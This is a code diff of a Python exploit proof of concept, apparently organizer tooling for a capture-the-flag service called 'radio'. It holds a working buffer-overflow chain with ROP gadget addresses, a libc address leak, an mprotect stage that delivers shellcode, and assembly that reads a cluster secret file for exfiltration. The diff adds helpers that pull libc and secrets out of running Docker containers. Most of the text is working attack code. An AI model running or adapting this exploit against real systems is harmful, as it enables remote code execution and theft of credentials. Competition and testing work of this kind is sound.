@@ -17,9 +17,19 @@ OFFSET = 232
 POP_RDI_RBP = 0x40F155; POP_RSI = 0x485e66; POP_RDX = 0x48c4d4; POP_RCX = 0x44894b
 PAGE = 0x88d000
 LIBDIR = os.environ.get("RADIO_TARGETS", "/tmp/radio_targets")
-LIBC = os.environ.get("FRONT_LIBC", LIBDIR + "/libc_v1.so.6")
+LIBC = os.environ.get("FRONT_LIBC")
 
-_l = ELF(LIBC, checksec=False)
+_l = None
+
+
+def _libc():
+    """libc of the shipped v1 image, loaded on demand. If there is no local
+    copy, it is copied out of the running front container, so the PoC needs no
+    pre-populated /tmp/radio_targets."""
+    global _l
+    if _l is None:
+        _l = ELF(LIBC or ensure_libc(1), checksec=False)
+    return _l
 _plt = {"send": 0x40A350, "recv": 0x40A1F0, "fcntl": 0x40A3E0, "pause": 0x40A030, "write": 0x40A230, "read": 0x40AAF0, "poll": 0x40AB80, "signal": 0x40A8D0}
 _got_write = 0x889140
 
@@ -171,7 +181,7 @@ exit:
     xor edi, edi
     syscall
 secret_path:
-    .asciz "/run/secrets/cluster_secret"
+    .asciz "/run/radio-secrets/cluster_secret"
 exfil_buf:
     .space 64
 """
@@ -225,8 +235,8 @@ class Tunnel:
         self.sA.close()
         if len(leak) != 8:
             raise RuntimeError("libc leak failed")
-        self.base = struct.unpack("<Q", leak)[0] - _l.symbols["write"]
-        self.mprotect = self.base + _l.symbols["mprotect"]
+        self.base = struct.unpack("<Q", leak)[0] - _libc().symbols["write"]
+        self.mprotect = self.base + _libc().symbols["mprotect"]
         self.sB = _send_overflow(payload_stage(self.mprotect), host, port)
         time.sleep(0.4)
         self.sB.sendall(SC)
@@ -276,24 +286,58 @@ def do_rpc(tun, secret, sid, opcode, payload=b"", rid=1):
 ROOT = os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
 
 
-def find_secret(version):
-    for pat in ("deploy/v%d/secrets/cluster_secret" % version,
-                "dist/v%d/secrets/cluster_secret" % version):
-        p = os.path.join(ROOT, pat)
-        if os.path.exists(p):
-            return open(p).read().strip().encode()
-    raise FileNotFoundError("cluster_secret for v%d not found under %s" % (version, ROOT))
+def _docker_ps():
+    """[(container_name, image_tag)] for running containers."""
+    import subprocess
+    out = subprocess.check_output(
+        ["docker", "ps", "--format", "{{.Names}}\t{{.Image}}"]).decode()
+    rows = []
+    for line in out.splitlines():
+        if "\t" in line:
+            name, image = line.split("\t", 1)
+            rows.append((name, image))
+    return rows
+
+
+def find_container(version, svc):
+    """Locate a running service container by its image tag ``radio/<svc>:vN``.
+
+    Independent of the Compose project name, so it works both for the local
+    ``radio-dist-vN`` test project and for the deployed ``radio-service``
+    project (where the container name carries no version at all).
+    """
+    v = int(version)
+    img = "radio/%s:v%d" % (svc, v)
+    rows = _docker_ps()
+    for name, image in rows:
+        if image == img:
+            return name
+    # tolerate a registry/repository prefix, e.g. docker.io/radio/social:v3
+    for name, image in rows:
+        if image.rsplit("/", 1)[-1] == "%s:v%d" % (svc, v):
+            return name
+    raise RuntimeError("no running v%d %s container (image %s)" % (v, svc, img))
+
+
+def ensure_libc(version, path=None):
+    """Return a local path to the image's libc for offset math, extracting it
+    from the running front container if it is not already on disk."""
+    import subprocess
+    v = int(version)
+    path = path or os.environ.get("RADIO_TARGETS_LIBC_V%d" % v) \
+        or os.path.join(LIBDIR, "libc_v%d.so.6" % v)
+    if os.path.exists(path) and os.path.getsize(path) > 0:
+        return path
+    os.makedirs(os.path.dirname(path) or ".", exist_ok=True)
+    name = find_container(v, "front")
+    subprocess.check_call(
+        ["docker", "cp", "%s:/lib/x86_64-linux-gnu/libc.so.6" % name, path],
+        stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    return path
 
 
 def find_auth(version):
-    import subprocess
-    names = subprocess.check_output(["docker", "ps", "--format", "{{.Names}}"]).decode().split()
-    cands = [n for n in names if n.endswith("-v%d-auth-1" % version)]
-    if not cands:
-        cands = [n for n in names if ("v%d-" % version) in n and n.endswith("-auth-1")]
-    if not cands:
-        raise RuntimeError("no running v%d auth container" % version)
-    return cands[0]
+    return find_container(version, "auth")
 
 
 def auth_ip(name):
@@ -308,6 +352,33 @@ def auth_ip(name):
         if v.get("IPAddress"):
             return v["IPAddress"]
     raise RuntimeError("no IPv4 for %s" % name)
+
+
+def service_ip(version, svc):
+    """IPv4 of <svc> on the internal network shared with front."""
+    return auth_ip(find_container(version, svc))
+
+
+def find_secret(version):
+    """Organizer-side shortcut only (the exploits themselves steal the secret
+    via the front RCE). Prefer a local secrets file, else copy it out of the
+    running container's per-VM secret volume."""
+    for pat in ("deploy/v%d/secrets/cluster_secret" % version,
+                "dist/v%d/secrets/cluster_secret" % version):
+        p = os.path.join(ROOT, pat)
+        if os.path.exists(p):
+            return open(p).read().strip().encode()
+    import subprocess, tempfile
+    name = find_container(version, "auth")
+    fd, tmp = tempfile.mkstemp()
+    os.close(fd)
+    try:
+        subprocess.check_call(
+            ["docker", "cp", "%s:/run/radio-secrets/cluster_secret" % name, tmp],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        return open(tmp, "rb").read().strip()
+    finally:
+        os.unlink(tmp)
 
 
 if __name__ == "__main__":
